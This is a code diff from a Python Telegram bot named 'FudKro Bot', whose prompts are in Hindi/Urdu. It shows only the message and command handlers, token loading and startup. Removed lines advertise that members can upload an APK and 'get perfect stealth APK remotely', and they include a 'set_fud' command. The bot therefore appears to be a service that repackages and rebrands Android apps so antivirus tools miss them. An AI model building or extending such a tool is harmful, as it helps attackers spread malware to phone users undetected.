+    if sess and (sess.get("awaiting") == "name" or sess.get("awaiting") is None):
+        if text.startswith("/"):
+            await msg.reply_text("App ka display name bhejo ya '🚀 START BUILD' dabao.")
+            return
+        sess["app_name"] = text[:80]
+        sess["awaiting"] = None
+        await msg.reply_text(_build_panel_text(sess), reply_markup=_build_panel_keyboard(sess))
+        return
+
+    if sess and sess.get("awaiting") == "logo":
+        await msg.reply_text("🖼️ Kripya logo ki image/photo bhejein, ya '🚀 START BUILD' dabao.")
+        return
+
+    await msg.reply_text("📤 Target .apk file bhejo, ya /start dabao.")
+
+
+def load_bot_token() -> str:
+    token = os.environ.get("BOT_TOKEN") or os.environ.get("TELEGRAM_BOT_TOKEN", "")
+    if token:
+        return token.strip()
+    token_file = WORK_DIR / "bot_token.txt"
+    if token_file.exists():
+        return token_file.read_text().strip()
+    return ""
+
+
+async def on_error(update: object, context: ContextTypes.DEFAULT_TYPE) -> None:
+    logger.warning("Telegram update error: %s", context.error)
+
+
+def main() -> None:
+    token = load_bot_token()
+    if not token:
+        raise SystemExit("BOT_TOKEN not set")
+
+    logger.info("Starting FudKro Bot | API=%s | OWNER=%s", API_URL, OWNER)
+    app = (
+        Application.builder()
+        .token(token)
+        .connect_timeout(20.0)
+        .read_timeout(30.0)
+        .write_timeout(30.0)
+        .build()
+    )
+
+    app.add_error_handler(on_error)
+    app.add_handler(ChatMemberHandler(track_my_chat_member, ChatMemberHandler.MY_CHAT_MEMBER))
+    app.add_handler(CommandHandler("start", start_cmd))
     app.add_handler(CommandHandler("help", help_cmd))
-    app.add_handler(CommandHandler("status", status_cmd))
-    app.add_handler(CommandHandler("set_fud", set_fud_cmd))
-    app.add_handler(MessageHandler(filters.Document.ALL, handle_apk_upload))
+    app.add_handler(CommandHandler("cancel", cancel_cmd))
+    app.add_handler(CommandHandler("setchannel", setchannel_cmd))
+    app.add_handler(CallbackQueryHandler(button_callback))
+    app.add_handler(MessageHandler(filters.Document.ALL, handle_document))
+    app.add_handler(MessageHandler(filters.PHOTO, handle_photo))
+    app.add_handler(MessageHandler((filters.TEXT | filters.FORWARDED) & ~filters.COMMAND, handle_text))
 
-    print("[+] Bot started - waiting for APK uploads from members...")
-    print("[+] Members can upload APK and get perfect stealth APK remotely!")
-    app.run_polling(allowed_updates=["message"])
+    app.run_polling(
+        allowed_updates=["message", "callback_query", "my_chat_member"],
+        bootstrap_retries=-1,
+    )
+
 
 if __name__ == "__main__":
     main()
